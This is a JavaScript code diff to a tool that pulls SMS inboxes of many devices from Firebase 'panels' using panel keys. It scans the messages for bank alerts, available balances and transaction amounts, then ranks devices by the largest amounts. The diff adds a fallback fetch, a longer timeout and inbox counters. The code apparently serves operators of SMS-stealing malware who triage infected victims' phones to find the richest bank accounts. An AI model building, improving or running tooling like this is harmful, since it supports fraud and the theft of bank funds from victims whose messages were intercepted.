@@ -74,29 +74,55 @@ function devicePassesPin(d, opts) {
   return true;
 }
 
+function trimMessageMap(data, limit) {
+  if (!data || typeof data !== 'object' || data.error) return null;
+  const entries = Object.entries(data);
+  if (entries.length <= limit) return data;
+  entries.sort((a, b) => {
+    const ka = String(a[0]);
+    const kb = String(b[0]);
+    if (/^\d{10,}$/.test(ka) && /^\d{10,}$/.test(kb)) return Number(ka) - Number(kb);
+    return ka.localeCompare(kb);
+  });
+  return Object.fromEntries(entries.slice(-limit));
+}
+
 async function fetchDeviceMessages(device, limit = 800) {
   const base = normalizeFirebaseUrl(device.panelUrl);
+  const path = `${base}/messages/${encodeURIComponent(device.id)}.json`;
+  const authKey = device.panelKey?.trim();
+  const timeoutMs = 9000;
+
+  const getJson = async url => {
+    const ctrl = new AbortController();
+    const timer = setTimeout(() => ctrl.abort(), timeoutMs);
+    try {
+      const res = await fetch(url, {
+        signal: ctrl.signal,
+        headers: { Accept: 'application/json' },
+      });
+      clearTimeout(timer);
+      if (!res.ok) return null;
+      const data = await res.json();
+      if (data?.error) return null;
+      return data;
+    } catch {
+      clearTimeout(timer);
+      return null;
+    }
+  };
+
   const params = new URLSearchParams({
     orderBy: '"$key"',
     limitToLast: String(limit),
   });
-  if (device.panelKey?.trim()) params.set('auth', device.panelKey.trim());
-  const ctrl = new AbortController();
-  const timer = setTimeout(() => ctrl.abort(), 4000);
-  try {
-    const res = await fetch(`${base}/messages/${encodeURIComponent(device.id)}.json?${params}`, {
-      signal: ctrl.signal,
-      headers: { Accept: 'application/json' },
-    });
-    clearTimeout(timer);
-    if (!res.ok) return null;
-    const data = await res.json();
-    if (data?.error) return null;
-    return data;
-  } catch {
-    clearTimeout(timer);
-    return null;
-  }
+  if (authKey) params.set('auth', authKey);
+  const ordered = await getJson(`${path}?${params}`);
+  if (ordered) return trimMessageMap(ordered, limit);
+
+  const qs = authKey ? `?${new URLSearchParams({ auth: authKey })}` : '';
+  const plain = await getJson(`${path}${qs}`);
+  return trimMessageMap(plain, limit);
 }
 
 function smsLimitForDays(days) {
@@ -122,11 +148,16 @@ function rowPassesTier(row, tier, opts) {
   return true;
 }
 
-async function scanDeviceSms(d, opts, tier, limit, results) {
+async function scanDeviceSms(d, opts, tier, limit, results, inboxStats) {
   try {
     const data = await fetchDeviceMessages(d, limit);
+    const inboxKeys = data && typeof data === 'object' ? Object.keys(data).length : 0;
+    if (inboxKeys) inboxStats.withInbox++;
     const r = processBankMessages(data, opts.days);
-    if (!r.bankSmsCount) return;
+    if (!r.bankSmsCount) {
+      if (inboxKeys) inboxStats.noBank++;
+      return;
+    }
     if (opts.avlBal && !r.maxBalance && !r.bankSms.some(m => /avl\s*bal/i.test(m.text))) return;
     const row = { ...d, bankSms: r.bankSms, maxBalance: r.maxBalance, maxTxn: r.maxTxn };
     row.peakAmount = devicePeakAmount(row);
@@ -206,6 +237,8 @@ export async function runSearch(panels, opts, onProgress) {
   const limit = smsLimitForDays(opts.days);
   let panelsDone = 0;
   let devicesSmsDone = 0;
+  let devicesWithInbox = 0;
+  let devicesInboxNoBank = 0;
 
   await mapPool(panels, PANEL_PARALLEL, async panel => {
     let devices = [];
@@ -219,7 +252,10 @@ export async function runSearch(panels, opts, onProgress) {
     const toScan = devices.filter(d => devicePassesStatus(d, opts) && devicePassesPin(d, opts));
     for (let k = 0; k < toScan.length; k += DEVICE_SMS_BATCH) {
       const chunk = toScan.slice(k, k + DEVICE_SMS_BATCH);
-      await Promise.all(chunk.map(d => scanDeviceSms(d, opts, tier, limit, results)));
+      const inboxStats = { withInbox: devicesWithInbox, noBank: devicesInboxNoBank };
+      await Promise.all(chunk.map(d => scanDeviceSms(d, opts, tier, limit, results, inboxStats)));
+      devicesWithInbox = inboxStats.withInbox;
+      devicesInboxNoBank = inboxStats.noBank;
       devicesSmsDone += chunk.length;
     }
 
@@ -264,6 +300,8 @@ export async function runSearch(panels, opts, onProgress) {
       panelsTotal: panels.length,
       scanned: devicesSmsDone,
       withBankSms: results.length,
+      withInbox: devicesWithInbox,
+      inboxNoBank: devicesInboxNoBank,
     },
     elapsed,
     tier,
